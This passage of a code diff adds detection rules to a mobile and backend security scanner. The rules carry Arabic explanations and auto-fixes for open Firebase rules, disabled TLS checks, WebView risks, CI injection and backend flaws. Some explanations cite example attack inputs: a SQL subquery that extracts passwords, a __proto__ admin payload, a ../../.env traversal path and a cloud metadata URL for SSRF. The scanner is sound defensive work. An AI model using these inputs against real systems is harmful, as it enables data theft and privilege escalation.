+    { id: 'fs-open-write', cat: 'firebase', sev: 'critical',
+      title: 'Firestore / Storage: الكتابة مفتوحة لأي حد',
+      why: 'أي حد في العالم (من غير تسجيل دخول) يقدر يمسح أو يعدّل كل الداتا أو يرفع ملفات على حسابك.',
+      fix: 'اقفل الكتابة على الأقل للمستخدمين المسجلين، والأحسن تحدد مين صاحب كل document.',
+      files: R.rules, re: /allow\s+(?=[^:;]*\b(write|create|update|delete)\b)[\w\s,]+:\s*if\s+true\s*;|allow\s+(?=[^:;]*\b(write|create|update|delete)\b)[\w\s,]+;/,
+      fix_: { safe: true, note: 'الكتابة بقت للمسجلين بس — لو في صفحة بتكتب من غير تسجيل دخول (زي طلب من الطاولة) فعّل Anonymous Auth.',
+        to: (m, line) => line.replace(/:\s*if\s+true\s*;/, ': if request.auth != null;').replace(/^(\s*allow\s+[\w\s,]+?)\s*;/, '$1: if request.auth != null;') } },
+    { id: 'fs-open-read', cat: 'firebase', sev: 'medium',
+      title: 'Firestore / Storage: القراءة مفتوحة لأي حد',
+      why: 'مقبول لو الداتا عامة فعلًا (منيو، منتجات). خطر لو فيها أرقام تليفونات أو طلبات أو بيانات عملاء.',
+      fix: 'سيبها مفتوحة للـ collections العامة بس، واقفل الباقي بـ request.auth.',
+      files: R.rules, re: /allow\s+(read|get|list)(\s*,\s*(read|get|list))*\s*:\s*if\s+true\s*;/,
+      when: (m, line, ctx) => /match\s+\/\{document=\*\*\}/.test(ctx.text.slice(Math.max(0, ctx.offset - 400), ctx.offset)) ? 'high' : 'medium' },
+    { id: 'fs-test-mode', cat: 'firebase', sev: 'high',
+      title: 'Firebase شغال بقواعد "وضع الاختبار" بتاريخ',
+      why: 'لحد التاريخ ده الداتا مفتوحة لأي حد، وبعده التطبيق هيقف فجأة.',
+      fix: 'استبدل شرط التاريخ بـ request.auth != null وقواعد لكل collection.',
+      files: R.rules, re: /if\s+request\.time\s*<\s*timestamp\.date\([^)]*\)\s*;/,
+      fix_: { safe: false, note: 'الشرط بقى للمسجلين بس — جرّب التطبيق بعدها.', to: (m, line) => line.replace(/if\s+request\.time\s*<\s*timestamp\.date\([^)]*\)\s*;/, 'if request.auth != null;') } },
+    { id: 'fs-any-user', cat: 'firebase', sev: 'medium',
+      title: 'أي مستخدم مسجّل يقدر يعدّل كل الداتا',
+      why: 'أي حد يعمل حساب في تطبيقك يقدر يمسح أو يعدّل داتا الناس التانية.',
+      fix: 'اربط كل document بصاحبه: allow write: if request.auth.uid == userId;',
+      files: R.rules, mre: /match\s+\/\{document=\*\*\}\s*\{\s*allow\s+[\w\s,]*\b(write|update|delete)\b[\w\s,]*:\s*if\s+request\.auth\s*!=\s*null\s*;/g },
+    { id: 'rtdb-open', cat: 'firebase', sev: 'critical',
+      title: 'Realtime Database مفتوحة',
+      why: 'أي حد يعرف رابط المشروع يقرا أو يكتب على الداتابيز كلها.',
+      fix: '".write": "auth != null" ودي أقل حاجة — والأحسن قواعد لكل مسار.',
+      files: R.rtdb, mre: /"\.(read|write)"\s*:\s*(true|"true")/g,
+      when: m => m[1] === 'write' ? 'critical' : 'medium',
+      fix_: { safe: true, mto: m => m[1] === 'write' ? '".write": "auth != null"' : null } },
+
+    /* ===== Android ===== */
+    { id: 'android-debuggable', cat: 'android', sev: 'high',
+      title: 'التطبيق debuggable في الـ Manifest',
+      why: 'أي حد يقدر يوصّل debugger بالتطبيق على موبايله ويقرا الذاكرة والتوكنات ويغيّر سلوكه.',
+      fix: 'امسح السطر — Gradle بيظبطه أوتوماتيك حسب نوع البيلد.',
+      files: R.manifest, re: /android:debuggable\s*=\s*"true"/,
+      fix_: { safe: true, to: (m, line) => line.replace(/android:debuggable\s*=\s*"true"/, 'android:debuggable="false"') } },
+    { id: 'android-backup', cat: 'android', sev: 'low',
+      title: 'allowBackup مفعّل',
+      why: 'بيانات التطبيق (والتوكنات اللي فيها) ممكن تتسحب بـ adb backup من موبايل مفتوح.',
+      fix: 'android:allowBackup="false" أو حدد ملفات الباك أب بـ dataExtractionRules.',
+      files: R.manifest, re: /android:allowBackup\s*=\s*"true"/,
+      fix_: { safe: true, to: (m, line) => line.replace(/android:allowBackup\s*=\s*"true"/, 'android:allowBackup="false"') } },
+    { id: 'android-cleartext', cat: 'android', sev: 'medium',
+      title: 'التطبيق مسموح له يتصل بـ http',
+      why: 'أي بيانات (تسجيل دخول، طلبات) ممكن تتقري على شبكة الواي فاي.',
+      fix: 'اقفلها واستخدم https لكل الـ APIs.',
+      files: R.xml, re: /android:usesCleartextTraffic\s*=\s*"true"|cleartextTrafficPermitted\s*=\s*"true"/,
+      fix_: { safe: false, note: 'لو التطبيق بيكلم سيرفر http هيقف — اتأكد إن كل الروابط https.',
+        to: (m, line) => line.replace(/(usesCleartextTraffic|cleartextTrafficPermitted)\s*=\s*"true"/, '$1="false"') } },
+    { id: 'android-user-ca', cat: 'android', sev: 'medium',
+      title: 'التطبيق بيثق في شهادات اليوزر',
+      why: 'سهل جدًا حد يركّب شهادة على الموبايل ويتجسس على كل اتصالات التطبيق.',
+      fix: 'خلّي <certificates src="user"/> جوه <debug-overrides> بس.',
+      files: R.xml, re: /<certificates\s+src\s*=\s*"user"/,
+      when: (m, line, ctx) => !/<debug-overrides>[\s\S]*<certificates\s+src\s*=\s*"user"[\s\S]*<\/debug-overrides>/.test(ctx.text) },
+    { id: 'android-exported', cat: 'android', sev: 'medium',
+      title: 'مكوّن Android مفتوح لأي تطبيق تاني (exported)',
+      why: 'أي تطبيق على الموبايل يقدر يشغّل الـ Activity/Service/Receiver ده ويبعتله بيانات أو يقرا من الـ Provider.',
+      fix: 'لو مش محتاج تطبيقات تانية تفتحه خليه android:exported="false"، أو ضيف android:permission.',
+      files: R.manifest, mre: /<(activity|activity-alias|service|receiver|provider)\b[^>]*android:exported\s*=\s*"true"[^>]*>/g,
+      when: (m, line, ctx) => {
+        if (/android:permission\s*=/.test(m[0])) return false;
+        const tag = m[1];
+        const body = ctx.text.slice(ctx.offset, ctx.offset + 1500).split(new RegExp('</' + tag + '>'))[0];
+        if (/android\.intent\.action\.MAIN|android\.intent\.category\.BROWSABLE|BIND_|FirebaseMessagingService|com\.google\.firebase|androidx\.|FileProvider/.test(body + m[0])) return false;
+        return tag === 'provider' ? 'high' : tag === 'activity' ? 'low' : 'medium';
+      } },
+    { id: 'webview-js-bridge', cat: 'android', sev: 'high',
+      title: 'WebView فيه addJavascriptInterface',
+      why: 'أي صفحة تتفتح في الـ WebView (حتى إعلان) تقدر تنادي كود Java/Kotlin بتاعك.',
+      fix: 'افتح جوه الـ WebView روابطك بس، وحط @JavascriptInterface على أقل عدد دوال.',
+      files: R.jvm, re: /\.addJavascriptInterface\s*\(/ },
+    { id: 'webview-file', cat: 'android', sev: 'high',
+      title: 'WebView مسموح له يقرا ملفات الجهاز',
+      why: 'صفحة خبيثة تقدر تقرا ملفات التطبيق الخاصة (داتابيز، توكنات) وتبعتها برّه.',
+      fix: 'خليهم false، واستخدم WebViewAssetLoader لو محتاج ملفات محلية.',
+      files: R.jvm, re: /(setAllowFileAccess|setAllowFileAccessFromFileURLs|setAllowUniversalAccessFromFileURLs|setAllowContentAccess)\s*\(\s*true\s*\)|\b(allowFileAccess|allowFileAccessFromFileURLs|allowUniversalAccessFromFileURLs)\s*=\s*true\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/(setAllow\w+\s*\(\s*)true(\s*\))/, '$1false$2').replace(/\b(allow\w+Access\w*)(\s*=\s*)true\b/, '$1$2false') } },
+    { id: 'ssl-proceed', cat: 'android', sev: 'critical',
+      title: 'WebView بيتجاهل أخطاء شهادة SSL',
+      why: 'handler.proceed() معناها "كمّل حتى لو الشهادة مزورة" — باب مفتوح للتجسس الكامل. وجوجل بلاي بترفض التطبيق بسببها.',
+      fix: 'استخدم handler.cancel() ووضّح لليوزر إن الاتصال مش آمن.',
+      files: R.jvm, re: /\b(handler|h)\s*\??\.proceed\s*\(\s*\)/,
+      when: (m, line, ctx) => /onReceivedSslError/.test(ctx.text),
+      fix_: { safe: true, to: (m, line) => line.replace(/\.proceed\s*\(\s*\)/, '.cancel()') } },
+    { id: 'trust-all', cat: 'android', sev: 'critical',
+      title: 'TrustManager بيقبل أي شهادة',
+      why: 'التشفير ملوش لازمة — أي حد يعمل شهادة مزورة ويقرا كل اتصالات التطبيق.',
+      fix: 'امسح الـ TrustManager المخصوص واستخدم الافتراضي، ولو محتاج Pinning استخدم network_security_config.',
+      files: R.jvm, re: /checkServerTrusted\s*\([^)]*\)\s*(:\s*Unit\s*)?(\{\s*\}|=\s*Unit|\{\s*\/\/[^\n]*\}|\{\s*return\s*;?\s*\})/ },
+    { id: 'hostname-all', cat: 'android', sev: 'critical',
+      title: 'HostnameVerifier بيوافق على أي دومين',
+      why: 'شهادة أي موقع هتتقبل كأنها شهادة سيرفرك.',
+      fix: 'امسح الـ HostnameVerifier المخصوص.',
+      files: R.jvm, re: /ALLOW_ALL_HOSTNAME_VERIFIER|AllowAllHostnameVerifier|(hostnameVerifier|HostnameVerifier)\s*[({][^;]{0,80}(->\s*true|return\s+true|\{\s*_\s*,\s*_\s*->\s*true)/ },
+    { id: 'world-readable', cat: 'android', sev: 'high',
+      title: 'ملفات مكشوفة لكل التطبيقات (MODE_WORLD_READABLE)',
+      why: 'أي تطبيق تاني على الموبايل يقرا أو يعدّل الملف.',
+      fix: 'استخدم Context.MODE_PRIVATE.',
+      files: R.jvm, re: /MODE_WORLD_(READABLE|WRITEABLE)/,
+      fix_: { safe: true, to: (m, line) => line.replace(/MODE_WORLD_(READABLE|WRITEABLE)/g, 'MODE_PRIVATE') } },
+    { id: 'android-prefs-secret', cat: 'android', sev: 'medium',
+      title: 'توكن أو باسورد في SharedPreferences عادي',
+      why: 'الملف بيتخزن كنص عادي، وعلى أي موبايل معمول له روت بيتقري بسهولة.',
+      fix: 'استخدم EncryptedSharedPreferences أو DataStore مع Android Keystore.',
+      files: R.jvm, re: /\.putString\s*\(\s*["'][^"']*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'android-log-secret', cat: 'android', sev: 'medium',
+      title: 'طباعة بيانات حساسة في Logcat',
+      why: 'أي حد يوصّل الموبايل بالكمبيوتر يشوف الـ Logs.',
+      fix: 'امسح السطر أو اطبع في الـ debug بس: if (BuildConfig.DEBUG).',
+      files: R.jvm, re: /\bLog\.[vdiwe]\s*\([^)]*(password|passwd|token|secret|otp|cvv|card)/i,
+      when: (m, line) => !/BuildConfig\.DEBUG/.test(line) },
+    { id: 'signing-secret', cat: 'android', sev: 'high',
+      title: 'باسورد التوقيع (keystore) مكتوب في الريبو',
+      why: 'مع ملف الـ keystore أي حد يقدر يوقّع نسخة مزيفة من تطبيقك ويطلع كأنها تحديث رسمي.',
+      fix: 'حط key.properties في .gitignore واقرا الباسوردات من متغيرات بيئة.',
+      files: /(key\.properties|gradle\.properties|build\.gradle(\.kts)?)$/i,
+      re: /\b(storePassword|keyPassword)\b\s*[=:]?\s*["']?([^"'\s$]{4,})/,
+      when: m => !PLACEHOLDER.test(m[2]) && !/System\.getenv|project\.|keystoreProperties|properties\[|\(|android\.injected/.test(m[2]) },
+
+    /* ===== iOS ===== */
+    { id: 'ats-off', cat: 'ios', sev: 'high',
+      title: 'App Transport Security مقفول (NSAllowsArbitraryLoads)',
+      why: 'التطبيق مسموح له يتصل بـ http من غير تشفير بأي دومين، وأبل بتطلب تبرير وقت المراجعة.',
+      fix: 'خليها false، ولو دومين معيّن محتاج http ضيفه في NSExceptionDomains بس.',
+      files: R.plist, mre: /<key>(NSAllowsArbitraryLoads|NSAllowsArbitraryLoadsInWebContent|NSExceptionAllowsInsecureHTTPLoads)<\/key>\s*<true\s*\/>/g,
+      when: m => m[1] === 'NSExceptionAllowsInsecureHTTPLoads' ? 'medium' : 'high',
+      fix_: { safe: false, note: 'لو التطبيق بيكلم سيرفر http هيقف — حوّل الروابط لـ https.', mto: m => m[0].replace(/<true\s*\/>/, '<false/>') } },
+    { id: 'ios-defaults-secret', cat: 'ios', sev: 'medium',
+      title: 'توكن أو باسورد في UserDefaults',
+      why: 'UserDefaults ملف plist عادي مش متشفر، بيتقري من الباك أب أو من موبايل جيلبريك.',
+      fix: 'خزّنها في Keychain (مثلًا بمكتبة KeychainAccess).',
+      files: R.apple, re: /(UserDefaults|NSUserDefaults)[^;\n]*(set|setObject|setValue)[^;\n]*forKey:\s*@?"[^"]*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'ios-uiwebview', cat: 'ios', sev: 'medium',
+      title: 'UIWebView قديم ومش آمن',
+      why: 'أبل وقفته ومبتقبلش تطبيقات بيه، وفيه ثغرات مش هتتصلح.',
+      fix: 'استبدله بـ WKWebView.',
+      files: R.apple, re: /\bUIWebView\b/ },
+    { id: 'ios-keychain-always', cat: 'ios', sev: 'medium',
+      title: 'Keychain بيتقري والموبايل مقفول',
+      why: 'kSecAttrAccessibleAlways بيخلي البيانات متاحة حتى قبل ما اليوزر يفتح الموبايل.',
+      fix: 'استخدم kSecAttrAccessibleAfterFirstUnlock أو WhenUnlocked.',
+      files: R.apple, re: /kSecAttrAccessibleAlways(ThisDeviceOnly)?\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/kSecAttrAccessibleAlways(ThisDeviceOnly)?\b/, (s, t) => 'kSecAttrAccessibleAfterFirstUnlock' + (t || '')) } },
+    { id: 'ios-trust-all', cat: 'ios', sev: 'critical',
+      title: 'التحقق من شهادة SSL مقفول في iOS',
+      why: 'أي حد على الشبكة يقدر يعمل نفسه السيرفر ويقرا كل البيانات.',
+      fix: 'شيل DisabledTrustEvaluator / قبول أي شهادة، واستخدم التحقق الافتراضي أو Pinning.',
+      files: R.apple, re: /DisabledTrustEvaluator|DisabledEvaluator|\.disableEvaluation|allowInvalidCertificates\s*=\s*(true|YES)|validatesDomainName\s*=\s*(false|NO)/ },
+    { id: 'ios-log-secret', cat: 'ios', sev: 'low',
+      title: 'طباعة بيانات حساسة في الـ Console',
+      why: 'الـ Logs بتتقري من الجهاز ومن تقارير الأعطال.',
+      fix: 'امسح السطر أو حطه جوه #if DEBUG.',
+      files: R.apple, re: /\b(print|NSLog|os_log|debugPrint)\s*\([^)]*(password|passwd|token|secret|otp)/i },
+
+    /* ===== Flutter ===== */
+    { id: 'dart-bad-cert', cat: 'flutter', sev: 'critical',
+      title: 'Flutter: badCertificateCallback بيقبل أي شهادة',
+      why: 'كل اتصالات التطبيق بقت مكشوفة لأي حد على نفس الشبكة.',
+      fix: 'امسح الـ callback، ولو السيرفر بشهادة خاصة استخدم SecurityContext بالشهادة دي بس.',
+      files: R.dart, re: /badCertificateCallback\s*=\s*\(?[^)]*\)?\s*(=>\s*true|\{\s*return\s+true\s*;?\s*\})/,
+      fix_: { safe: true, note: 'الدالة بقت ترجع false = ترفض الشهادات المزورة.', to: (m, line) => line.replace(/=>\s*true/, '=> false').replace(/return\s+true/, 'return false') } },
+    { id: 'dart-prefs-secret', cat: 'flutter', sev: 'medium',
+      title: 'Flutter: توكن أو باسورد في SharedPreferences',
+      why: 'SharedPreferences بيتخزن كنص عادي على أندرويد و iOS.',
+      fix: 'استخدم flutter_secure_storage (مجانية): await storage.write(key: "token", value: token);',
+      files: R.dart, re: /\.setString\s*\(\s*["'][^"']*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'dart-print-secret', cat: 'flutter', sev: 'low',
+      title: 'Flutter: طباعة بيانات حساسة',
+      why: 'print بيطلع في Logcat حتى في نسخة الـ release.',
+      fix: 'استخدم debugPrint جوه if (kDebugMode) أو امسح السطر.',
+      files: R.dart, re: /\b(print|debugPrint|log)\s*\([^)]*(password|passwd|token|secret|otp)/i,
+      when: (m, line) => !/assert\(\s*\(\)|kDebugMode/.test(line) },
+    { id: 'dart-webview-js', cat: 'flutter', sev: 'low',
+      title: 'WebView في Flutter بجافاسكريبت مفتوح على روابط خارجية',
+      why: 'لو بتفتح روابط مش بتاعتك، الصفحة تقدر تتواصل مع التطبيق عن طريق الـ JavaScriptChannel.',
+      fix: 'اعمل NavigationDelegate يمنع أي دومين غير دومينك.',
+      files: R.dart, re: /JavaScriptMode\.unrestricted|javascriptMode:\s*JavascriptMode\.unrestricted/,
+      when: (m, line, ctx) => /JavaScriptChannel|addJavaScriptChannel|javascriptChannels/.test(ctx.text) && !/NavigationDelegate|navigationDelegate/.test(ctx.text) },
+
+    /* ===== GitHub Actions ===== */
+    { id: 'gha-injection', cat: 'ci', sev: 'high',
+      title: 'GitHub Actions: نص من issue أو PR جوه أمر run',
+      why: 'أي حد يفتح issue بعنوان فيه أوامر يشغّلها على الـ runner ويسرق الـ secrets.',
+      fix: 'حط القيمة في env: الأول واستخدمها كـ "$TITLE" جوه الأمر.',
+      files: R.wf, re: /\$\{\{\s*github\.event\.(issue|pull_request|comment|review|review_comment|head_commit|discussion)\.[\w.]*(title|body|message|name|ref|label)\s*\}\}/,
+      when: (m, line) => !/^\s*(env|with|if)\b|^\s*[\w-]+:\s*\$\{\{/.test(line) },
+    { id: 'gha-prt', cat: 'ci', sev: 'high',
+      title: 'GitHub Actions: pull_request_target بيعمل checkout لكود الـ PR',
+      why: 'كود أي حد بيبعت PR بيتنفذ ومعاه صلاحيات الكتابة والـ secrets بتوعك.',
+      fix: 'استخدم pull_request بدلها، أو متعملش checkout لـ head الـ PR.',
+      files: R.wf, mre: /pull_request_target[\s\S]*?ref:\s*\$\{\{\s*github\.event\.pull_request\.head\.(sha|ref)/g },
+
+    /* ===== طبقة الثغرات المستخبية ===== */
+    { id: 'secret-fallback', cat: 'secrets', sev: 'high',
+      title: 'سر ليه قيمة احتياطية مكتوبة في الكود',
+      why: 'لو متغير البيئة اتنسي على السيرفر، التطبيق بيشتغل بالقيمة المكتوبة — وأي حد شاف الكود يعرفها ويزوّر توكنات دخول.',
+      fix: 'لو المتغير مش موجود وقّف التشغيل: if (!process.env.JWT_SECRET) throw new Error("JWT_SECRET missing")',
+      files: R.code,
+      re: /(process\.env\.|process\.env\[["']|os\.environ\.get\(\s*["']|os\.getenv\(\s*["']|getenv\(\s*["']|Platform\.environment\[["'])(\w*(SECRET|KEY|TOKEN|PASS|PRIVATE|SALT)\w*)["']?\]?\s*(\|\||\?\?|,|\bor\b)\s*["'`]([^"'`\s]{4,})["'`]/i },
+    { id: 'sql-injection-ml', cat: 'backend', sev: 'high',
+      title: 'استعلام SQL متقسم على كذا سطر وفيه متغير جوه ${}',
+      why: 'حتى لو باقي الاستعلام بيستخدم ?، أي ${} جوه نص الـ SQL (خصوصًا ORDER BY أو اسم عمود) بيدخل زي ما هو — المهاجم يبعت sort=(SELECT password FROM users LIMIT 1) ويطلع الداتا.',
+      fix: 'القيم تبقى ? دايمًا. وأسماء الأعمدة والاتجاه (ORDER BY) اختارهم من قايمة مسموحة: const col = ["price","created_at"].includes(sort) ? sort : "created_at";',
+      files: /\.(m?js|cjs|ts|dart|kt)$/i,
+      mre: /`[^`]*\b(?:SELECT\s[^`]*?\sFROM|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b[^`]*\$\{[^}]+\}[^`]*`/gi,
+      when: m => m[0].includes('\n') && (m[0].match(/\$\{[^}]+\}/g) || []).some(x => !/^\$\{\s*radarSqlId\(/.test(x)) && !/^\$\{\s*(placeholders|cols|columns|fields|table|tableName)\s*\}$/.test((m[0].match(/\$\{[^}]+\}/g) || []).join('')) },
+    { id: 'nosql-where', cat: 'backend', sev: 'critical',
+      title: 'MongoDB $where فيه متغيرات (JavaScript Injection)',
+      why: '$where بيشغّل جافاسكريبت جوه قاعدة البيانات — أي مدخل يوصله يقدر يرجّع كل الداتا أو يوقّف السيرفر بلوب لا نهائي.',
+      fix: 'استبدل $where بفلاتر عادية: { userId: id, stocks: { $gt: threshold } }',
+      files: /\.(m?js|cjs|ts)$/i, re: /\$where["']?\s*:\s*(`[^`]*\$\{|["'][^"']*["']\s*\+|\w)/ },
+    { id: 'hardcoded-crypto-key', cat: 'secrets', sev: 'high',
+      title: 'مفتاح تشفير أو IV ثابت مكتوب في الكود',
+      why: 'أي حد يفك التطبيق (apktool أو قراءة الـ JS) ياخد المفتاح ويفك كل البيانات المتشفرة — التشفير بقى شكلي.',
+      fix: 'ولّد المفتاح وخزّنه في Android Keystore / iOS Keychain، أو خلّي التشفير على السيرفر. والـ IV يتولّد عشوائي مع كل عملية.',
+      files: /\.(java|kt|dart|swift|m?js|cjs|ts|cs)$/i,
+      re: /\b(?:String|val|var|const|let|final|static\s+final\s+String|private\s+(?:static\s+)?(?:final\s+)?String)\s+(\w*(?:key|secret|iv|salt|passphrase|cipher)\w*)\s*(?::\s*\w+\s*)?=\s*["'`]([^"'`]{8,})["'`]|\bbyte\[\]\s+(\w*(?:iv|key)\w*)\s*=\s*\{/i,
+      when: (m, line, ctx) => /Cipher|createCipheriv|CryptoJS|SecretKeySpec|encrypt|AES|IvParameterSpec|Encrypter/i.test(ctx.text) && !PLACEHOLDER.test(m[2] || 'x') && !/(name|alias|label|prefs?|storage|header|field)\b/i.test(m[1] || '') },
+    { id: 'jwt-decode', cat: 'backend', sev: 'critical',
+      title: 'jwt.decode بيتستخدم مكان jwt.verify للدخول',
+      why: 'decode بيقرا التوكن من غير ما يتأكد من التوقيع — أي حد يكتب توكن بإيده فيه role: "admin" ويدخل لوحة التحكم.',
+      fix: 'استخدم jwt.verify(token, secret, { algorithms: ["HS256"] }) جوه try/catch وارجع 401 لو فشل.',
+      files: /\.(m?js|cjs|ts)$/i, re: /\bjwt\.decode\s*\(/,
+      when: (m, line, ctx) => /req\.user\s*=|\bnext\s*\(\s*\)|status\(\s*401/.test(ctx.text) ? 'critical' : 'low' },
+    { id: 'backdoor', cat: 'backend', sev: 'critical',
+      title: 'باب خلفي: صلاحية أدمن من باراميتر في الطلب',
+      why: 'أي حد يضيف الباراميتر ده للرابط يبقى أدمن. شرط NODE_ENV مش حماية — لو اتنسي على السيرفر الباب مفتوح للعالم.',
+      fix: 'امسح الكود ده خالص. لو محتاجه في التجربة استخدم حساب أدمن تجريبي بدل باراميتر.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      mre: /if\s*\(?[^\n{]*(req\.(query|body|headers|params|cookies)|request\.(args|GET|headers)|\$_(GET|REQUEST|COOKIE))[^\n{]*\)?\s*[{:]?[^}]{0,160}?\b(role|is_?admin|isAdmin|admin)\b["']?\s*[:=]\s*(["']admin["']|(?:true|True|1)\b)/g,
+      when: m => !/if\s*\(\s*false\b/.test(m[0]) },
+    { id: 'loose-compare', cat: 'backend', sev: 'high',
+      title: 'مقارنة مفتاح سري بـ == أو من غير timingSafeEqual',
+      why: 'لو المفتاح مش متظبط على السيرفر والهيدر مش مبعوت، undefined == undefined بترجع true والكل يدخل. والمقارنة العادية كمان بتسرّب المفتاح حرف حرف بالتوقيت.',
+      fix: 'اتأكد إن المفتاح موجود الأول، وقارن بـ crypto.timingSafeEqual(Buffer.from(a), Buffer.from(b)).',
+      files: /\.(m?js|cjs|ts)$/i,
+      re: /(req\.(get|header)\(\s*["'][^"']*(key|token|secret|signature|auth)[^"']*["']\s*\)|req\.(headers|query|body)(\.[\w]*(key|token|secret|signature)\w*|\[["'][\w-]*(key|token|secret|signature)[\w-]*["']\]))\s*(!=|==)=?\s*[\w$.[\]"']+|[\w$.]*(key|token|secret|signature)\w*\s*(!=|==)=?\s*req\.(get|header|headers|query|body)/i,
+      when: (m, line) => /timingSafeEqual|\b[\w.]+\s*&&\s*req\.[^&|]*===/.test(line) ? false : /[^=!]==[^=]|!=[^=]/.test(m[0]) ? 'high' : 'medium' },
+    { id: 'predictable-token', cat: 'backend', sev: 'high',
+      title: 'توكن أو كود سري متكوّن من الوقت أو الـ ID',
+      why: 'Date.now() والـ ID أرقام ممكن تتخمن — المهاجم يحسب توكن استرجاع الباسورد ويغيّر باسورد أي حد.',
+      fix: 'crypto.randomBytes(32).toString("hex") في Node، أو secrets.token_urlsafe() في Python.',
+      files: R.code, re: /\b(\w*(token|reset|otp|code|secret|nonce|salt|invite|verif)\w*)\s*[:=]\s*[^;\n]*(Date\.now\(\)|new Date\(\)\.getTime\(\)|time\.time\(\)|uniqid\(|millisecondsSinceEpoch|System\.currentTimeMillis\(\))/i,
+      when: (m, line) => !/exp|time|date|ttl|age|At$|created|updated|until|stamp|duration|delay/i.test(m[1]) && !/randomBytes|randomUUID|getRandomValues|secrets\.|Random\.secure|SecureRandom/.test(line) },
+    { id: 'redos', cat: 'backend', sev: 'medium',
+      title: 'Regex ممكن يوقّع السيرفر (ReDoS)',
+      why: 'الـ regex فيه تكرار جوه تكرار — نص طويل مقصود يخلّي المعالج يلف ثواني أو دقايق، والسيرفر كله يقف.',
+      fix: 'شيل التكرار المتداخل (زي (x+)+)، أو استخدم مكتبة validator للإيميل، وحط حد لطول النص قبل الـ regex.',
+      files: /\.(m?js|cjs|jsx|ts|tsx|py|php\d?|java|kt|dart|rb)$/i,
+      re: /(?:^|[=(,:!&|?{;]|return)\s*\/(?![*/\s])((?:\\.|\[(?:\\.|[^\]\\])*\]|[^/\\\n])+)\/[gimsuy]*|(?:RegExp|compile|Pattern\.compile|preg_match(?:_all)?)\s*\(\s*r?["'`]([^"'`]+)["'`]/,
+      when: m => /\((?:[^()\\]|\\.)*?(?:[+*]|\{\d+,\d*\})(?:[^()\\]|\\.)*?\)(?:[+*]|\{\d+,\d*\})|\((?:[^()\\]|\\.)*\((?:[^()\\]|\\.)*\)(?:[+*]|\{\d+,\d*\})(?:[^()\\]|\\.)*\)(?:[+*]|\{\d+,\d*\})/.test(m[1] || m[2] || '') },
+    { id: 'proto-pollution', cat: 'backend', sev: 'high',
+      title: 'دمج كائنات من غير حماية من __proto__ (Prototype Pollution)',
+      why: 'لو اتبعت للدالة JSON فيه "__proto__": {"isAdmin": true}، كل الكائنات في السيرفر هتورث الخاصية دي — تخطي صلاحيات أو وقوع السيرفر.',
+      fix: 'تجاهل المفاتيح الخطيرة في اللوب: if (key === "__proto__" || key === "constructor" || key === "prototype") continue;',
+      files: /\.(m?js|cjs|ts)$/i,
+      mre: /for\s*\(\s*(?:const|let|var)\s+(\w+)\s+in\s+(\w+)\s*\)\s*\{[\s\S]{0,400}?\w+\[\1\]\s*=/g,
+      when: (m, line, ctx) => {
+        const body = ctx.text.slice(ctx.offset, ctx.offset + 500);
+        if (/__proto__|hasOwnProperty|Object\.hasOwn/.test(body)) return false;
+        const fn = ctx.text.slice(0, ctx.offset).match(/function\s+(\w+)\s*\([^)]*\)\s*\{[^]*$/);
+        return fn && new RegExp('\\b' + fn[1] + '\\s*\\(').test(body) ? 'high' : 'medium';
+      },
+      fix_: { safe: true, note: 'ضفت سطر بيتجاهل __proto__ و constructor و prototype.',
+        mto: m => m[0].replace(/\{(\r?\n)([ \t]*)/, (s, nl, ind) => `{${nl}${ind}if (${m[1]} === '__proto__' || ${m[1]} === 'constructor' || ${m[1]} === 'prototype') continue;${nl}${ind}`) } },
+    { id: 'mass-assignment', cat: 'backend', sev: 'high',
+      title: 'حفظ req.body كله في الداتابيز (Mass Assignment)',
+      why: 'اليوزر يقدر يبعت حقول إنت مش متوقعها زي role: "admin" أو balance أو verified وتتحفظ عادي.',
+      fix: 'اختار الحقول المسموحة بس: const { name, phone } = req.body; واحفظهم هما بس.',
+      files: /\.(m?js|cjs|ts)$/i,
+      re: /\.(create|insert\w*|update\w*|findByIdAndUpdate|findOneAndUpdate|set|save|upsert|build)\s*\([^;]*(?<![\w.])req\.body\s*[,)]|Object\.assign\s*\([^,]+,\s*req\.body\s*\)|\{\s*\.\.\.req\.body\s*[,}]/,
+      when: (m, line) => !/\.\.\.rest\s*\}\)\s*=>\s*rest\)\(req\.body\)/.test(line) },
+    { id: 'path-traversal-2', cat: 'backend', sev: 'high',
+      title: 'مسار ملف متكوّن من مدخلات اليوزر (Path Traversal)',
+      why: 'path.join مبيمنعش ../ — المهاجم يطلب ../../.env أو ../config.js ويقرا أسرار السيرفر.',
+      fix: 'استخدم path.basename(name)، أو اتأكد إن path.resolve(file).startsWith(path.resolve(UPLOAD_DIR) + path.sep).',
+      files: /\.(m?js|cjs|ts|py)$/i,
+      mre: /(\w+)\s*=\s*(?:path\.(?:join|resolve)|os\.path\.join)\s*\([^)]*(?:req\.(?:params|query|body)|request\.(?:args|form))[^)]*\)[\s\S]{0,400}?(?:sendFile|readFile\w*|createReadStream|download|unlink\w*|send_file|open)\s*\(\s*\1\b/g,
+      when: m => !/basename|secure_filename/.test(m[0].split('\n')[0]),
+      fix_: { safe: true, note: 'اسم الملف بقى بيعدي على path.basename فمبقاش يقدر يطلع برّه الفولدر.',
+        mto: m => m[0].replace(/(req\.(?:params|query|body)(?:\.\w+|\[["']\w+["']\]))/, 'path.basename(String($1))') } },
+    { id: 'ssrf', cat: 'backend', sev: 'high',
+      title: 'السيرفر بيفتح أي رابط اليوزر يبعته (SSRF)',
+      why: 'المهاجم يخلّي سيرفرك يطلب روابط داخلية زي http://169.254.169.254 (مفاتيح السحابة) أو localhost ويقرا الرد.',
+      fix: 'اسمح بدومينات معيّنة بس، وارفض أي IP داخلي (10.x, 127.x, 169.254.x, 192.168.x) بعد ما تحل الدومين.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
